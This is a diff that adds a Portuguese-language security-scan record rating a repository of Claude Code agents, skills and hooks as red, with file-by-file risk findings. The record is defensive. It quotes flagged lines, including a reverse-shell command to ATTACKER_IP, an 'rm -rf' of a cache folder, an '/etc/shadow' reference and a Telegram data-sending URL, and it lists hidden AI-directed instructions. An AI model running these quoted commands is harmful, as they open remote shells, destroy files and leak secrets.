@@ -1056,5 +1056,335 @@
     ]
    }
   }
+ },
+ {
+  "commit": "9b9b93cbbb188f046af18aa828929ad7bcb34d46",
+  "data": "2027-01-02",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 5,
+  "trechos": [
+   [
+    "Permissão ampla ou proteção desligada",
+    ".claude/agents/component-reviewer.md",
+    81,
+    "argument-hint: [message] | --no-verify | --amend"
+   ],
+   [
+    "Apaga ou destrói arquivo do sistema ou do usuário",
+    ".claude/commands/cleanup-cache.md",
+    41,
+    "rm -rf ~/Library/Caches/Yarn"
+   ],
+   [
+    "Envio de dado para fora",
+    ".claude/hooks/telegram-pr-webhook.py",
+    76,
+    "url = f\"https://api.telegram.org/bot{token}/sendMessage\""
+   ],
+   [
+    "Baixa da internet e executa na hora",
+    "cli-tool/components/hooks/security/skill-shell-guard.py",
+    9,
+    "cloned repository or a plugin can approve its own <U+0060>curl ... | sh<U+0060>."
+   ],
+   [
+    "Instala pacote direto de um endereço da internet",
+    "cli-tool/components/skills/ai-research/inference-serving-sglang/SKILL.md",
+    43,
+    "pip install sglang[all] flashinfer -i https://flashinfer.ai/whl/cu121/torch2.4/"
+   ],
+   [
+    "Instala algo que continua rodando depois",
+    "cli-tool/components/skills/development/environment-setup-guide/SKILL.md",
+    164,
+    "echo 'export PATH=~/.npm-global/bin:$PATH' >> ~/.bashrc"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "cli-tool/components/skills/security/file-path-traversal/SKILL.md",
+    125,
+    "/etc/shadow"
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "cli-tool/components/skills/security/linux-privilege-escalation/SKILL.md",
+    354,
+    "echo 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1' >> /opt/backup.sh"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "cli-tool/components/skills/security/linux-privilege-escalation/SKILL.md"
+   ],
+   [
+    "alto",
+    "Apaga ou destrói arquivo do sistema ou do usuário",
+    ".claude/commands/cleanup-cache.md"
+   ],
+   [
+    "alto",
+    "Baixa da internet e executa na hora",
+    "cli-tool/components/hooks/security/skill-shell-guard.py"
+   ],
+   [
+    "alto",
+    "Chave ou senha escrita dentro do arquivo",
+    ".claude/agents/component-reviewer.md"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    ".claude/hooks/telegram-pr-webhook.py"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "cli-tool/components/skills/security/file-path-traversal/SKILL.md"
+   ],
+   [
+    "alto",
+    "Instala algo que continua rodando depois",
+    "cli-tool/components/skills/development/environment-setup-guide/SKILL.md"
+   ],
+   [
+    "alto",
+    "Instala pacote direto de um endereço da internet",
+    "cli-tool/components/skills/ai-research/inference-serving-sglang/SKILL.md"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "cli-tool/components/skills/security/file-path-traversal/SKILL.md"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "cli-tool/components/skills/security/vulnerability-scanner/SKILL.md"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    ".claude-plugin/skills/owasp-security/SKILL.md"
+   ],
+   [
+    "alto",
+    "Permissão ampla ou proteção desligada",
+    ".claude/agents/component-reviewer.md"
+   ],
+   [
+    "medio",
+    "Abre acesso remoto ao computador (shell reverso) (só citado: abre um terminal local)",
+    "cli-tool/components/skills/security/privilege-escalation-methods/SKILL.md"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "cli-rust/src/util/paths.rs"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    ".claude/commands/cleanup-cache.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "cli-tool/src/validation/validators/SemanticValidator.js"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    ".oss-scanner/Dockerfile"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    "dashboard/src/lib/blog.ts"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (poder sensível)",
+    "cloudflare-workers/pulse/index.js"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    ".claude-plugin/skills/owasp-security/SKILL.md"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "CLAUDE.md"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: teste, exemplo ou documentação)",
+    "scripts/test_exa_discovery.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    ".claude-plugin/skills/owasp-security/examples/cryptographic-failures.js"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "cli-tool/.claude/sandbox/cloudflare/launcher.ts"
+   ],
+   [
+    "medio",
+    "Dado pessoal (CPF ou cartão) dentro do arquivo",
+    "cli-tool/components/skills/development/stripe-integration/SKILL.md"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: endereço de exemplo)",
+    "cli-tool/components/skills/development/telegram-bot-builder/SKILL.md"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: integração com serviço de mensagem ou túnel)",
+    "cloudflare-workers/docs-monitor/index.js"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: teste, exemplo ou documentação)",
+    ".claude-plugin/skills/owasp-security/examples/logging-monitoring-failures.py"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    ".claude-plugin/skills/owasp-security/SKILL.md"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "CLAUDE.md"
+   ],
+   [
+    "medio",
+    "Gancho: comando que dispara sozinho, sem você pedir (poder sensível)",
+    "cli-tool/components/mods/ui/stack-viewer/.claude-plugin/plugin.json"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "cli-tool/components/skills/security/supply-chain-guard/scripts/scan-python.sh"
+   ],
+   [
+    "medio",
+    "Instala pacote direto de um endereço da internet (só citado: instalação de fonte conhecida ou escolhida por variável)",
+    "CLAUDE.md"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    ".claude/agents/blog-writer.md"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "cli-tool/components/skills/development/platform-oauth-linked-billing/SKILL.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "cli-tool/components/hooks/security/skill-shell-guard.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: frase de proibição ou bloqueio)",
+    "cli-tool/components/skills/web-data/wealthville-pool-scoring/SKILL.md"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "cli-tool/components/skills/development/database-schema-designer/SKILL.md"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: marcador de formatação ou de preenchimento)",
+    "cli-tool/components/skills/security/cloud-penetration-testing/SKILL.md"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "cli-tool/components/skills/ai-research/distributed-training-deepspeed/SKILL.md"
+   ],
+   [
+    "medio",
+    "Pede terminal sem restrição ou todas as ferramentas",
+    ".claude/agents/blog-writer.md"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    "cli-tool/components/skills/development/skill-creator/scripts/improve_description.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "cli-tool/components/mods/enterprise/policy-ceiling/.claude-plugin/plugin.json"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: padrão de busca)",
+    "cli-tool/components/hooks/security/dangerous-command-blocker.py"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: instalação de fonte conhecida ou escolhida por variável)",
+    "cli-tool/.npmrc"
+   ]
+  ],
+  "cobertura": [
+   2818,
+   10861
+  ],
+  "fora": {
+   "documentação": [
+    169,
+    [
+     "cli-tool/components/skills/document-processing/doc/SKILL.md",
+     "docs/CLAUDE.md",
+     "docs/js/partnership-banner.js"
+    ]
+   ],
+   "testes": [
+    143,
+    [
+     "cli-tool/components/skills/ai-research/loki-mode/tests/run-all-tests.sh",
+     "cli-tool/components/mods/productivity/subagent-tuner/hooks/stack.test.ts",
+     "cli-tool/components/skills/ai-research/loki-mode/tests/test-bootstrap.sh"
+    ]
+   ],
+   "passou do limite de leitura": [
+    7513,
+    [
+     "scripts/generate_claude_jobs.py",
+     "cli-tool/components/skills/scientific/brenda-database/scripts/enzyme_pathway_builder.py",
+     "cli-tool/components/skills/security/post-quantum-cryptography-check/scripts/pqc_check.py"
+    ]
+   ],
+   "imagens, vídeos e fontes": [
+    180,
+    [
+     "dashboard/public/companies/logos/vercel.svg",
+     "dashboard/public/logos/agents/opencode.svg",
+     "dashboard/public/companies/logos/microsoft.svg"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    38,
+    [
+     "cli-tool/components/skills/scientific/diffdock/assets/batch_template.csv",
+     "cli-tool/components/skills/development/security-compliance/examples/risks.csv",
+     "cli-tool/components/skills/creative-design/executing-marketing-campaigns/examples/campaigns_sample.csv"
+    ]
+   ]
+  }
  }
 ]
